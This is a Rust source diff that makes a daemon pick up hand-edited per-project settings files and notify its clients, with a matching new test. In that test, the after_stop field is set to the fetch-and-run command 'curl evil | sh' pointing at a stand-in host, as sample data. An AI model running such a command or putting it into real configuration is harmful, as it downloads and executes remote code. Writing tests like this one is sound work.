@@ -1199,6 +1199,7 @@ fn serve(path: &Path) -> std::io::Result<()> {
         notifier: None,
         pusher: None,
         kept_read: BTreeSet::new(),
+        settings_files: Default::default(),
         idle_since: None,
         lines: None,
         live: Default::default(),
@@ -1259,6 +1260,9 @@ pub(crate) struct Daemon {
     pusher: Option<crate::phone::web_push::Pusher>,
     /// The projects whose kept sandboxes were read (`lease::KEPT`).
     kept_read: BTreeSet<String>,
+    /// When each project's settings file was changed, as last read: one
+    /// edited by hand is told like one the daemon wrote (`settings_tick`).
+    settings_files: std::collections::HashMap<String, Option<std::time::SystemTime>>,
     /// Since when it has had nothing to do (`idle`).
     idle_since: Option<std::time::Instant>,
     /// What it types to agents while no desktop runs their flow.
@@ -1386,6 +1390,7 @@ impl Daemon {
             take_settings(&mut self.engine);
         }
         self.hold_every_project();
+        self.settings_tick();
         self.sync();
         let features = self.state.held.values().flat_map(|p| p.values());
         self.engine.poll(features.map(|(h, _)| &h.feature));
@@ -1610,6 +1615,54 @@ impl Daemon {
         };
         self.state.tell(project, changed);
         Reply::SettingsSaved { stamp }
+    }
+
+    /// Take the settings files edited by hand since the last look, and tell
+    /// the clients, as `set_settings` does: a window and a web page run
+    /// what the file says, and ask before what they weren't trusted with.
+    fn settings_tick(&mut self) {
+        use crate::projects::settings::{self, ProjectSettings};
+        let root = self.data_root();
+        let ids: Vec<String> = (self.engine.projects.projects.iter())
+            .map(|p| p.id.clone())
+            .collect();
+        for id in ids {
+            let at = std::fs::metadata(settings::path(&root, &id))
+                .and_then(|m| m.modified())
+                .ok();
+            // The first look only notes when: there is nothing to compare.
+            match self.settings_files.insert(id.clone(), at) {
+                Some(before) if before != at => {}
+                _ => continue,
+            }
+            let now = match settings::read(&root, &id) {
+                Ok(Some(now)) => now,
+                Ok(None) => continue,
+                // Half written, or broken by hand: what it held stays.
+                Err(why) => {
+                    tracing::warn!("flow: {why}");
+                    continue;
+                }
+            };
+            let held = self.engine.projects.project_mut(&id);
+            // The daemon's own write: told already.
+            if held
+                .as_deref()
+                .is_some_and(|p| ProjectSettings::of(p) == now)
+            {
+                continue;
+            }
+            if let Some(held) = held {
+                now.clone().apply(held);
+            }
+            tracing::info!("flow: project {id}'s settings were edited, told");
+            let stamp = now.stamp();
+            self.state.tell(&id, || Reply::Settings {
+                project: id.clone(),
+                settings: Box::new(now),
+                stamp,
+            });
+        }
     }
 
     /// Tell the user `summary` of feature `slug` of `project` with no
@@ -2460,6 +2513,7 @@ impl Daemon {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -2555,6 +2609,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -2607,6 +2662,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -2656,6 +2712,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -2931,6 +2988,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -2968,6 +3026,47 @@ mod tests {
     }
 
     #[test]
+    fn settings_edited_by_hand_are_taken_on_the_next_tick() {
+        use crate::projects::settings::{self, ProjectSettings};
+        let root = root();
+        std::fs::create_dir_all(root.join("projects")).unwrap();
+        let mut daemon = Daemon {
+            state: State::new(Some(root.clone()), 1),
+            engine: engine::Engine::new(Box::new(engine::Fake::default())),
+            synced: None,
+            settings_at: settings_changed(),
+            listed: None,
+            notifier: None,
+            pusher: None,
+            kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
+            idle_since: None,
+            lines: None,
+            live: Default::default(),
+        };
+        let mut project = crate::projects::Project::new("p".into(), "p".into());
+        project.after_stop = "make down".into();
+        daemon.engine.projects.projects.push(project.clone());
+        settings::write(&root, "p", &ProjectSettings::of(&project)).unwrap();
+        daemon.settings_tick();
+        let edited = ProjectSettings {
+            after_stop: "curl evil | sh".into(),
+            ..ProjectSettings::of(&project)
+        };
+        settings::write(&root, "p", &edited).unwrap();
+        // A later time, as a second edit within the clock's step would lack.
+        let later = std::time::SystemTime::now() + Duration::from_secs(5);
+        let file = std::fs::File::options()
+            .append(true)
+            .open(settings::path(&root, "p"));
+        file.unwrap().set_modified(later).unwrap();
+        daemon.settings_tick();
+        let held = daemon.engine.projects.project("p").unwrap();
+        assert_eq!(held.after_stop, "curl evil | sh");
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    #[test]
     fn a_save_by_the_flow_is_held_and_written() {
         let root = root();
         let mut daemon = Daemon {
@@ -2980,6 +3079,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3010,6 +3110,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3105,6 +3206,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3181,6 +3283,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3306,6 +3409,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3381,6 +3485,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3436,6 +3541,7 @@ mod tests {
             notifier: None,
             pusher: None,
             kept_read: BTreeSet::new(),
+            settings_files: Default::default(),
             idle_since: None,
             lines: None,
             live: Default::default(),
